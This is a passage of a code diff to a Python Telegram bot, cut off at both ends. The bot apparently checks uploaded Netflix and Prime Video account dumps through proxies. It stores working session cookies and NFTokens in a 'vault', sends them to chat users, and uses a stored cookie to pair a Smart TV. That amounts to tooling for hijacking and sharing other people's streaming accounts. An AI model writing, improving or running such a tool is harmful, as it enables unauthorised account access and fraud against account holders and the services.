+                    THREADS, SEEN_TTL_DAYS, len(PROXIES)), main_menu(chat_id))
 
 
 def cmd_reset(chat_id, svc=None):
     removed = reset_seen(svc)
     label = SERVICE_LABEL.get(svc, "both services") if svc else "both services"
-    send_message(chat_id, "♻️ Duplicate history cleared for <b>%s</b> (%d file(s))."
-                 % (label, removed), main_menu(chat_id))
+    send_message(chat_id, "♻️ Cleared <b>%s</b> (%d file(s))." % (label, removed),
+                 main_menu(chat_id))
 
 
 # ======================================================================
-# CALLBACK ROUTER
+# ROUTERS
 # ======================================================================
 def on_callback(cb):
     chat_id = cb["message"]["chat"]["id"]
     message_id = cb["message"]["message_id"]
-    data = cb.get("data") or ""
-    parts = data.split("|")
+    parts = (cb.get("data") or "").split("|")
     kind = parts[0]
-
     answer_cb(cb["id"])
 
     if kind == "m":
         edit_message(chat_id, message_id, "🏠 <b>Menu</b>", main_menu(chat_id))
-        return
-
-    if kind == "r":
-        svc = parts[1] if len(parts) > 1 and parts[1] in SEEN_FILES else None
+    elif kind == "r":
         if not is_admin(chat_id):
             return
-        reset_seen(svc)
+        reset_seen(None)
         edit_message(chat_id, message_id, "♻️ Duplicate history cleared.", main_menu(chat_id))
-        return
-
-    if kind == "s":
+    elif kind == "s":
         svc = parts[1]
         PENDING.setdefault(chat_id, {})["svc"] = svc
         rows = [[{"text": "📂 Open vault", "callback_data": "v|%s|all|0" % svc},
                  {"text": "🏠 Menu", "callback_data": "m|"}]]
         if is_admin(chat_id):
-            text = ("%s <b>%s</b> selected.\n\nSend a <b>.txt</b>, <b>.zip</b> or <b>.rar</b> now."
+            text = ("%s <b>%s</b> selected.\n\nSend <b>.txt</b>, <b>.zip</b> or <b>.rar</b> now."
                     % (SERVICE_ICON[svc], SERVICE_LABEL[svc]))
         else:
-            text = ("%s <b>%s</b> selected.\n\nChecking is admin-only — you can still browse the vault."
+            text = ("%s <b>%s</b> selected.\n\nChecking is admin-only — browsing works."
                     % (SERVICE_ICON[svc], SERVICE_LABEL[svc]))
         edit_message(chat_id, message_id, text, rows)
-        return
-
-    if kind == "v":
+    elif kind == "v":
         svc = parts[1]
         plan = parts[2] if len(parts) > 2 else "all"
         page = int(parts[3]) if len(parts) > 3 and parts[3].isdigit() else 0
         text, rows = render_vault(chat_id, svc, plan, page)
         edit_message(chat_id, message_id, text, rows)
-        return
-
-    if kind == "a":
+    elif kind == "a":
         svc = parts[1]
-        idx = int(parts[2]) if parts[2].isdigit() else 0
+        idx = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 0
         text, rows = account_card(chat_id, svc, idx)
         edit_message(chat_id, message_id, text, rows)
-        return
-
-    if kind == "k":
+    elif kind == "k":
         svc = parts[1]
-        idx = int(parts[2]) if parts[2].isdigit() else 0
+        idx = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 0
         items = load_vault(chat_id, svc)
         if idx >= len(items):
             return
         item = items[idx]
-        cookie = item.get("cookie", "")
-        payload = cookie
+        payload = item.get("cookie", "")
         if item.get("nftoken"):
             payload += "\n\nNFToken:\n" + item["nftoken"]
         send_message(chat_id, "<pre>%s</pre>" % esc(payload))
-        link = "https://www.netflix.com/login" if svc == "nf" else "https://www.amazon.com/gp/video/settings"
-        send_message(chat_id, "🔗 %s" % link, [[{"text": "⬅️ Back",
-                                                 "callback_data": "a|%s|%d" % (svc, idx)}]],
+        link = ("https://www.netflix.com/login" if svc == "nf"
+                else "https://www.amazon.com/gp/video/settings")
+        send_message(chat_id, "🔗 %s" % link,
+                     [[{"text": "⬅️ Back", "callback_data": "a|%s|%d" % (svc, idx)}]],
                      preview=True)
-        return
-
-    if kind == "t":
+    elif kind == "t":
         svc = parts[1]
-        idx = int(parts[2]) if parts[2].isdigit() else 0
+        idx = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 0
         PENDING.setdefault(chat_id, {})["tv"] = (svc, idx)
-        send_message(chat_id, "📺 Send the <b>6-character</b> TV code now.")
-        return
+        send_message(chat_id, "📺 Send the <b>6-character</b> TV code.")
 
 
-# ======================================================================
-# MESSAGE ROUTER
-# ======================================================================
 def on_message(msg):
     chat_id = msg["chat"]["id"]
     user = msg.get("from") or {}
@@ -1233,7 +1274,7 @@ def on_message(msg):
 
     if "document" in msg:
         if not is_admin(chat_id):
-            send_message(chat_id, "⛔ Checking is admin-only. You can still browse:",
+            send_message(chat_id, "⛔ Checking is admin-only. Browsing is open:",
                          [[{"text": "📂 Netflix", "callback_data": "v|nf|all|0"},
                            {"text": "📂 Prime", "callback_data": "v|pv|all|0"}]])
             return
@@ -1249,11 +1290,11 @@ def on_message(msg):
         elif cmd == "netflix":
             PENDING.setdefault(chat_id, {})["svc"] = "nf"
             send_message(chat_id, "🔴 Netflix selected. Send .txt / .zip / .rar."
-                         if is_admin(chat_id) else "🔴 Netflix selected. Browsing only for guests.")
+                         if is_admin(chat_id) else "🔴 Netflix selected. Browsing only.")
         elif cmd == "prime":
             PENDING.setdefault(chat_id, {})["svc"] = "pv"
-            send_message(chat_id, "🔵 Prime Video selected. Send .txt / .zip / .rar."
-                         if is_admin(chat_id) else "🔵 Prime Video selected. Browsing only for guests.")
+            send_message(chat_id, "🔵 Prime selected. Send .txt / .zip / .rar."
+                         if is_admin(chat_id) else "🔵 Prime selected. Browsing only.")
         elif cmd == "accounts":
             send_message(chat_id, "📂 Choose a vault:", [[
                 {"text": "🔴 Netflix", "callback_data": "v|nf|all|0"},
@@ -1283,16 +1324,16 @@ def on_message(msg):
         if idx >= len(items):
             send_message(chat_id, "❌ Account vanished.")
             return
-        wait = send_message(chat_id, "📺 Pairing <code>%s</code>…" % esc(text))
+        send_message(chat_id, "📺 Pairing <code>%s</code>…" % esc(text))
         result = pair_smart_tv(items[idx].get("cookie", ""), text, next_proxy())
         if result.get("success"):
-            send_message(chat_id, "✅ TV activated with code <code>%s</code>." % esc(text))
+            send_message(chat_id, "✅ TV activated with <code>%s</code>." % esc(text))
         else:
             send_message(chat_id, "❌ %s" % esc(result.get("error", "failed")))
 
 
 # ======================================================================
-# MAIN LOOP
+# MAIN
 # ======================================================================
 def set_commands():
     api("setMyCommands", commands=[
